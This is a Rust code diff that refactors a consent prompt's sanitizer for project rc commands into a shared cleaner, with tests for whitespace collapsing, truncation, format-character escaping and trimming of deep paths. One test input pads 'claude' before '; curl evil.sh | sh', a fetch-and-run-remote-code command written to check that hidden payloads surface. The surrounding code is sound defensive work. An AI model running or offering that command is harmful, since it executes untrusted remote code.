@@ -36,46 +36,18 @@ pub(super) const fn plan(resume: bool, has_user_tabs: bool, project: Option<Cons
     }
 }
 
-/// Longest command the consent prompt shows before cutting it short.
+/// Longest command the consent prompt shows before cutting it short, in
+/// columns.
 const SHOWN_COMMAND_COLS: usize = 120;
 
-/// Zero-width and bidi format characters. They draw nothing, so left in they
-/// could make a command read as something other than what runs.
-fn is_invisible_format(c: char) -> bool {
-    matches!(
-        u32::from(c),
-        0x00AD | 0x061C | 0x180E | 0x200B..=0x200F | 0x202A..=0x202E | 0x2060..=0x206F | 0xFEFF
-    )
-}
-
-/// Text from a project's rc as the consent prompt shows it. Control and
-/// invisible characters are escaped, so none reaches the terminal or fakes a
-/// line of the prompt; whitespace runs collapse, so padding can't push a
-/// payload out of view; and past [`SHOWN_COMMAND_COLS`] it is cut with a count
-/// of what's hidden, so a long command reads as long rather than as its prefix.
+/// Text from a project's rc as the consent prompt shows it: through the one
+/// cleaner (`spyc_jar::clean::shown`), so no control or format character
+/// reaches the terminal or fakes a line of the prompt, padding can't push a
+/// payload out of view, and past [`SHOWN_COMMAND_COLS`] it is cut with a
+/// count of what's hidden, so a long command reads as long rather than as
+/// its prefix.
 pub(super) fn shown(text: &str) -> String {
-    let mut out = String::new();
-    let mut in_space = false;
-    for c in text.trim().chars() {
-        if c.is_control() || is_invisible_format(c) {
-            out.extend(c.escape_default());
-            in_space = false;
-        } else if c.is_whitespace() {
-            if !in_space {
-                out.push(' ');
-            }
-            in_space = true;
-        } else {
-            out.push(c);
-            in_space = false;
-        }
-    }
-    if display_width(&out) <= SHOWN_COMMAND_COLS {
-        return out;
-    }
-    let kept = crate::ui::display_truncate(&out, SHOWN_COMMAND_COLS);
-    let hidden = out.chars().count() - kept.chars().count();
-    format!("{kept}… (+{hidden} more chars)")
+    spyc_jar::clean::shown(text, SHOWN_COMMAND_COLS)
 }
 
 /// Break `text` into rows of at most `width` columns, by grapheme, with
@@ -270,7 +242,10 @@ impl App {
                     if expanded.is_dir() {
                         expanded
                     } else {
-                        bad_cwds.push(crate::paths::display_tilde(&expanded));
+                        bad_cwds.push(spyc_jar::clean::shown_path(
+                            &crate::paths::display_tilde(&expanded),
+                            spyc_jar::clean::NAME_AT_MOST,
+                        ));
                         self.state.default_pane_cwd()
                     }
                 }
@@ -290,7 +265,7 @@ impl App {
                     && let Some(pane_tabs) = self.runtime.project_mut().pane_tabs.as_mut()
                     && let Some(entry) = pane_tabs.tabs_mut().last_mut()
                 {
-                    entry.info.label.clone_from(label);
+                    entry.info.relabel(label);
                 }
             }
         }
@@ -387,7 +362,7 @@ mod app_tests {
     }
 
     /// A startup tab whose cwd isn't a directory opens in the default one, and
-    /// the flash names the directory, the half the user can act on.
+    /// the flash names the directory by its end, the half the user can act on.
     #[test]
     fn a_startup_tab_whose_cwd_is_gone_is_named() {
         let tmp = tempfile::tempdir().unwrap();
@@ -396,15 +371,49 @@ mod app_tests {
             let mut app = App::test_app(tmp.path().to_path_buf());
             let tab = PaneTabConfig {
                 command: "cat".to_owned(),
-                cwd: Some(gone.clone()),
+                cwd: Some(gone),
                 label: None,
                 agent: None,
             };
             app.seed_startup_tabs(&[tab], None);
             let flash = app.flash_text().unwrap_or_default();
+            assert!(flash.contains("/gone"), "{flash}");
+        });
+    }
+
+    /// A deep cwd is cut so its end survives: the last component, the one
+    /// that tells it from its neighbours, shows, inside the bound (#1868).
+    /// The path is built here rather than under the OS temp dir, whose
+    /// length differs from one system to the next.
+    #[test]
+    fn a_deep_gone_cwd_keeps_its_last_component_inside_the_bound() {
+        use unicode_width::UnicodeWidthStr as _;
+        let tmp = tempfile::tempdir().unwrap();
+        crate::state::with_state_root(tmp.path(), || {
+            let mut gone = std::path::PathBuf::from("/nonexistent-spyc-1868");
+            for depth in 0..8 {
+                gone.push(format!("a-directory-at-depth-{depth}"));
+            }
+            gone.push("the-last-component");
+            assert!(gone.as_os_str().len() >= 120, "premise: a deep path");
+            let mut app = App::test_app(tmp.path().to_path_buf());
+            let tab = PaneTabConfig {
+                command: "cat".to_owned(),
+                cwd: Some(gone),
+                label: None,
+                agent: None,
+            };
+            app.seed_startup_tabs(&[tab], None);
+            let flash = app.flash_text().unwrap_or_default();
+            let shown = flash
+                .split_once("default cwd: ")
+                .and_then(|(_, rest)| rest.strip_suffix(')'))
+                .unwrap_or_else(|| panic!("no cwd named: {flash}"));
+            assert!(shown.ends_with("/the-last-component"), "{shown}");
             assert!(
-                flash.contains(&crate::paths::display_tilde(&gone)),
-                "{flash}"
+                shown.width() <= spyc_jar::clean::NAME_AT_MOST,
+                "{} columns: {shown}",
+                shown.width()
             );
         });
     }
@@ -657,14 +666,48 @@ mod tests {
         }
     }
 
+    /// #1868: the cut's count fits inside the bound, so the one cleaner shown
+    /// again leaves its text as it was.
     #[test]
     fn shown_collapses_padding_and_says_how_much_it_cut() {
         let padded = format!("claude{}; curl evil.sh | sh", " ".repeat(500));
         assert_eq!(shown(&padded), "claude ; curl evil.sh | sh");
         let long = format!("x{}", "y".repeat(400));
         let out = shown(&long);
-        assert!(out.ends_with("… (+281 more chars)"), "{out}");
-        assert!(display_width(&out) <= SHOWN_COMMAND_COLS + 20);
+        assert!(out.ends_with("… (+300 more chars)"), "{out}");
+        assert_eq!(display_width(&out), SHOWN_COMMAND_COLS);
+        assert_eq!(shown(&out), out);
+    }
+
+    /// #1868: every format character (Unicode's Cf, one of each range) is
+    /// escaped, among them those the consent prompt's list missed.
+    #[test]
+    fn shown_escapes_every_format_character() {
+        for c in [
+            '\u{00AD}',
+            '\u{0600}',
+            '\u{061C}',
+            '\u{06DD}',
+            '\u{070F}',
+            '\u{0890}',
+            '\u{08E2}',
+            '\u{180E}',
+            '\u{200B}',
+            '\u{202E}',
+            '\u{2066}',
+            '\u{206A}',
+            '\u{FEFF}',
+            '\u{FFF9}',
+            '\u{110BD}',
+            '\u{13430}',
+            '\u{1BCA0}',
+            '\u{1D173}',
+            '\u{E0001}',
+        ] {
+            let out = shown(&format!("a{c}b"));
+            let escaped: String = c.escape_default().collect();
+            assert_eq!(out, format!("a{escaped}b"), "{c:?}");
+        }
     }
 
     #[test]
